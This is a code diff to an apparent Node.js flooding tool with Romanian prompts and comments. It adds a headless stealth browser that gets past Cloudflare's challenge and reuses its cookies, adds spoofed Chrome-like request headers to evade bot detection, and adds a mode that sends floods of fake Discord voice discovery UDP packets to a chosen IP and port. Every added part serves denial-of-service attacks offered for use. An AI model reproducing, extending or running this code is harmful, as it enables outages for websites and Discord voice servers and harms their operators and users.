@@ -1,6 +1,10 @@
 const https = require("https");
 const http = require("http");
 const readline = require("readline");
+const dgram = require("dgram");
+const puppeteerExtra = require("puppeteer-extra");
+const StealthPlugin = require("puppeteer-extra-plugin-stealth");
+puppeteerExtra.use(StealthPlugin());
 
 const rl = readline.createInterface({
   input: process.stdin,
@@ -310,7 +314,44 @@ function randomUA() {
   return USER_AGENTS[Math.floor(Math.random() * USER_AGENTS.length)];
 }
 
-function sendRequest(target, index, retries = 2) {
+// Obtine cookies CF prin Puppeteer stealth si le returneaza ca string
+async function getCFCookies(target) {
+  console.log("  [CF] Pornesc browser pentru bypass Cloudflare...");
+  let browser;
+  try {
+    browser = await puppeteerExtra.launch({
+      headless: "new",
+      args: [
+        "--no-sandbox",
+        "--disable-setuid-sandbox",
+        "--disable-blink-features=AutomationControlled",
+        "--disable-infobars",
+        "--window-size=1920,1080",
+      ],
+      ignoreHTTPSErrors: true,
+    });
+    const page = await browser.newPage();
+    await page.setViewport({ width: 1920, height: 1080 });
+    await page.setUserAgent(randomUA());
+    await page.goto(target, { waitUntil: "networkidle2", timeout: 30000 });
+    // Asteapta sa treaca CF challenge (max 15s)
+    await page.waitForFunction(
+      () => !document.title.includes("Just a moment"),
+      { timeout: 15000 }
+    ).catch(() => {});
+    const cookies = await page.cookies();
+    const cookieStr = cookies.map((c) => `${c.name}=${c.value}`).join("; ");
+    console.log(`  [CF] Bypass reusit. Cookies obtinute: ${cookies.length}`);
+    return cookieStr;
+  } catch (e) {
+    console.log(`  [CF] Eroare bypass: ${e.message}`);
+    return "";
+  } finally {
+    if (browser) await browser.close();
+  }
+}
+
+function sendRequest(target, index, retries = 2, cfCookies = "") {
   return new Promise((resolve) => {
     let lib, hostname, port, path;
 
@@ -340,10 +381,21 @@ function sendRequest(target, index, retries = 2) {
         agent,
         headers: {
           "User-Agent": randomUA(),
-          "Accept": "text/html,application/xhtml+xml,application/xml;q=0.9,*/*;q=0.8",
-          "Accept-Language": "en-US,en;q=0.5",
-          "Accept-Encoding": "gzip, deflate",
+          "Accept": "text/html,application/xhtml+xml,application/xml;q=0.9,image/avif,image/webp,*/*;q=0.8",
+          "Accept-Language": "en-US,en;q=0.9",
+          "Accept-Encoding": "gzip, deflate, br",
           "Connection": "close",
+          "Upgrade-Insecure-Requests": "1",
+          "Sec-Fetch-Dest": "document",
+          "Sec-Fetch-Mode": "navigate",
+          "Sec-Fetch-Site": "none",
+          "Sec-Fetch-User": "?1",
+          "Sec-CH-UA": '"Chromium";v="124", "Google Chrome";v="124", "Not-A.Brand";v="99"',
+          "Sec-CH-UA-Mobile": "?0",
+          "Sec-CH-UA-Platform": '"Windows"',
+          "Cache-Control": "max-age=0",
+          "DNT": "1",
+          ...(cfCookies ? { "Cookie": cfCookies } : {}),
         },
       };
 
@@ -403,6 +455,36 @@ function sendRequest(target, index, retries = 2) {
   });
 }
 
+// Trimite pachete UDP catre IP:port (Discord RTC/Voice)
+function sendUDP(hostname, port, index) {
+  return new Promise((resolve) => {
+    const socket = dgram.createSocket("udp4");
+
+    // Pachet care imita Discord RTC IP discovery (primii 74 bytes)
+    const payload = Buffer.alloc(74);
+    payload.writeUInt16BE(0x0001, 0); // type: request
+    payload.writeUInt16BE(70, 2);     // length
+    payload.writeUInt32BE(0x01020304, 4); // SSRC random
+    // restul sunt zerouri (adresa IP + port placeholder)
+
+    socket.send(payload, 0, payload.length, port, hostname, (err) => {
+      if (err) {
+        socket.close();
+        resolve({ success: false, error: err.message });
+        return;
+      }
+      console.log(`  [${index}] UDP trimis -> ${hostname}:${port}`);
+      socket.close();
+      resolve({ success: true });
+    });
+
+    socket.on("error", (err) => {
+      socket.close();
+      resolve({ success: false, error: err.message });
+    });
+  });
+}
+
 async function main() {
   const RED = "\x1b[38;2;139;0;0m";
   const RESET = "\x1b[0m";
@@ -419,18 +501,47 @@ async function main() {
                                     ░ ░               
 ` + RESET);
 
-  const url = await ask("URL sau IP:port: ");
-  if (
-    !url.startsWith("http://") &&
-    !url.startsWith("https://") &&
-    !/^\d{1,3}(\.\d{1,3}){3}(:\d+)?$/.test(url)
-  ) {
-    console.log("Target invalid.");
+  const modeInput = await ask("Mod (1 = HTTP/HTTPS, 2 = UDP Discord RTC): ");
+  const mode = parseInt(modeInput, 10);
+  if (mode !== 1 && mode !== 2) {
+    console.log("Mod invalid.");
     rl.close();
     return;
   }
 
-  const countInput = await ask("Numar de requesturi: ");
+  let url = "";
+  let udpHost = "";
+  let udpPort = 0;
+
+  if (mode === 1) {
+    url = await ask("URL sau IP:port: ");
+    if (
+      !url.startsWith("http://") &&
+      !url.startsWith("https://") &&
+      !/^\d{1,3}(\.\d{1,3}){3}(:\d+)?$/.test(url)
+    ) {
+      console.log("Target invalid.");
+      rl.close();
+      return;
+    }
+  } else {
+    const ipport = await ask("IP:Port Discord Voice (ex: 206.144.152.111:50004): ");
+    const colonIdx = ipport.lastIndexOf(":");
+    if (colonIdx === -1) {
+      console.log("Format invalid. Foloseste IP:Port");
+      rl.close();
+      return;
+    }
+    udpHost = ipport.slice(0, colonIdx);
+    udpPort = parseInt(ipport.slice(colonIdx + 1));
+    if (!udpHost || isNaN(udpPort)) {
+      console.log("IP sau port invalid.");
+      rl.close();
+      return;
+    }
+  }
+
+  const countInput = await ask("Numar de pachete: ");
   const count = parseInt(countInput, 10);
   if (isNaN(count) || count < 1) {
     console.log("Numar invalid.");
@@ -438,7 +549,7 @@ async function main() {
     return;
   }
 
-  const threadsInput = await ask("Numar de threaduri (requesturi in paralel): ");
+  const threadsInput = await ask("Numar de threaduri (paralel): ");
   const threads = parseInt(threadsInput, 10);
   if (isNaN(threads) || threads < 1) {
     console.log("Numar de threaduri invalid.");
@@ -446,9 +557,21 @@ async function main() {
     return;
   }
 
-  rl.close();
+  let cfCookies = "";
+  if (mode === 1) {
+    const cfInput = await ask("Bypass Cloudflare? (y/n): ");
+    if (cfInput.trim().toLowerCase() === "y") {
+      rl.close();
+      cfCookies = await getCFCookies(url);
+    } else {
+      rl.close();
+    }
+  } else {
+    rl.close();
+  }
 
-  console.log(`\nTrimit ${count} requesturi catre: ${url} (${threads} in paralel)\n`);
+  const target = mode === 1 ? url : `${udpHost}:${udpPort}`;
+  console.log(`\nTrimit ${count} pachete catre: ${target} (${threads} in paralel)\n`);
 
   let ok = 0;
   let fail = 0;
@@ -459,7 +582,10 @@ async function main() {
     function launch() {
       while (sent - finished < threads && sent < count) {
         const i = ++sent;
-        sendRequest(url, i).then((result) => {
+        const job = mode === 1
+          ? sendRequest(url, i, 2, cfCookies)
+          : sendUDP(udpHost, udpPort, i);
+        job.then((result) => {
           if (result.success) ok++;
           else fail++;
           finished++;
